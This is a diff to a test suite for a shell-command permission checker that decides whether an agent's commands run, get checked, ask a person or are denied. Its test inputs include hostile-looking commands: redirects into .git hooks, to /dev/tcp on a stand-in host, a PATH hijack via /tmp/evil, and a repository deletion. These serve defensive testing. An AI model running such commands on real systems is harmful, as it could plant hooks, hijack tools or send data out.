@@ -223,9 +223,9 @@ describe("decideBash", () => {
 
   it("runs in an isolated auto sandbox, and checks outside one", () => {
     expect(decide("make build", "auto", { isolated: true })).toEqual({ kind: "run", by: "isolated" });
-    expect(decide("make build", "auto", { isolated: false })).toEqual({ kind: "classify", rules: ["make build *"] });
+    expect(decide("make build", "auto", { isolated: false })).toEqual({ kind: "classify", rules: ["make build *"], allowed: [] });
     expect(decide("for x in a; do rm $x; done", "auto", { isolated: true })).toEqual({ kind: "run", by: "isolated" });
-    expect(decide("for x in a; do rm $x; done", "auto", { isolated: false })).toEqual({ kind: "classify", rules: [] });
+    expect(decide("for x in a; do rm $x; done", "auto", { isolated: false })).toEqual({ kind: "classify", rules: [], allowed: [] });
   });
 
   it("asks for pushes, GitHub writes and sudo in every mode, isolated or not", () => {
@@ -266,6 +266,77 @@ describe("decideBash", () => {
     expect(decide("make clean all", "auto", { rules, isolated: true })).toMatchObject({ kind: "deny", rule: "make clean *" });
     expect(decide("ls && cat x", "auto", { rules, isolated: true })).toMatchObject({ kind: "ask", rules: [] });
     expect(decide("ls && make && echo ok", "manual", { rules })).toMatchObject({ kind: "run", by: "rule" });
+  });
+
+  describe("allow rules in auto mode, where nothing contains the command", () => {
+    const rules: CommandRule[] = [
+      { pattern: "gh *", action: "allow" },
+      { pattern: "make *", action: "allow" },
+    ];
+
+    it("checks a command a rule covers, and names the rule", () => {
+      expect(decide("gh repo delete a/b --yes", "auto", { rules })).toEqual({ kind: "classify", rules: [], allowed: ["gh *"] });
+      expect(decide("make build", "auto", { rules })).toEqual({ kind: "classify", rules: [], allowed: ["make *"] });
+      // Each rule once, and a rule for only the part that has none.
+      expect(decide("make a && gh pr merge 1 && make b && npm test", "auto", { rules })).toEqual({
+        kind: "classify",
+        rules: ["npm test *"],
+        allowed: ["make *", "gh *"],
+      });
+    });
+
+    it("runs a read-only command at once, though a rule covers it too", () => {
+      expect(decide("gh pr view 439 --comments", "auto", { rules })).toEqual({ kind: "run", by: "readonly" });
+      // Nor is the check told of a rule that covers only the reading.
+      expect(decide("gh pr view 439 && touch x", "auto", { rules })).toMatchObject({ kind: "classify", allowed: [] });
+    });
+
+    it("checks a GitHub write whose rule covers all but its redirect, rather than always asking", () => {
+      const command = "gh api graphql -f query='{ viewer { login } }' > /tmp/out.json && node -e 'x'";
+      expect(decide(command, "auto", { rules })).toEqual({ kind: "classify", rules: [], allowed: ["gh *"] });
+      expect(decide(command, "auto")).toMatchObject({ kind: "ask" });
+      // Only a redirect is forgiven: not an environment that changes what runs.
+      expect(decide("PATH=/tmp/evil gh pr merge 1", "auto", { rules })).toMatchObject({ kind: "ask" });
+      expect(decide("/tmp/evil/gh pr merge 1", "auto", { rules })).toMatchObject({ kind: "ask" });
+    });
+
+    it("still asks the person where the redirect writes into .git, a device or an unknown place", () => {
+      for (const to of [".git/hooks/pre-commit", "/work/repo/.git/config", "sub/.GIT/hooks/x", "$OUT", "/dev/tcp/x.example/80", "/tmp/*"]) {
+        expect(decide(`gh api repos/a/b -f x=1 > ${to}`, "auto", { rules }), to).toMatchObject({ kind: "ask", rules: [] });
+      }
+      expect(decide("gh api repos/a/b -f x=1 > .git/hooks/pre-commit", "auto", { rules })).toMatchObject({
+        reason: "Your rule `gh *` allows this command, but not where it redirects.",
+      });
+      // Nor is the check told that the rule allows such a write.
+      expect(decide("make > .git/hooks/pre-commit", "auto", { rules })).toMatchObject({ kind: "classify", allowed: [] });
+    });
+
+    it("still always asks about a push no rule covers, beside one that is covered", () => {
+      expect(decide("gh pr merge 1 && git push", "auto", { rules })).toMatchObject({ kind: "ask", rules: ["git push *"] });
+    });
+
+    it("keeps deny and ask rules ahead of the check", () => {
+      const more: CommandRule[] = [...rules, { pattern: "gh repo *", action: "deny" }, { pattern: "gh pr merge *", action: "ask" }];
+      expect(decide("gh repo delete a/b", "auto", { rules: more })).toMatchObject({ kind: "deny" });
+      expect(decide("gh pr merge 1", "auto", { rules: more })).toMatchObject({ kind: "ask" });
+    });
+
+    it("lets a rule run its command in manual mode and in an isolated sandbox, as before", () => {
+      expect(decide("gh pr merge 1", "manual", { rules })).toEqual({ kind: "run", by: "rule", rule: "gh *" });
+      expect(decide("gh pr merge 1", "auto", { rules, isolated: true })).toEqual({ kind: "run", by: "rule", rule: "gh *" });
+      expect(decide("gh pr merge 1 > /tmp/x", "auto", { rules, isolated: true })).toEqual({ kind: "run", by: "isolated" });
+    });
+  });
+
+  it("says why it asks where the mode alone is not why", () => {
+    const rules: CommandRule[] = [{ pattern: "gh *", action: "allow" }];
+    const why = (command: string, mode: BashMode = "manual") => (decide(command, mode, { rules }) as { reason: string }).reason;
+    expect(why("git push", "auto")).toBe("Pushing, GitHub writes and sudo always ask, unless one of your rules allows them.");
+    expect(why("gh pr merge 1 > /tmp/x")).toBe("Your rule `gh *` allows this command, but not where it redirects.");
+    // The redirect is not all that asks here.
+    expect(why("gh pr merge 1 > /tmp/x && git push")).toContain("always ask");
+    expect(why("gh pr merge 1 > /tmp/x && npm test")).toContain("always ask");
+    expect(why("npm test")).toBe("");
   });
 
   it("is only as allowed as its least allowed part", () => {
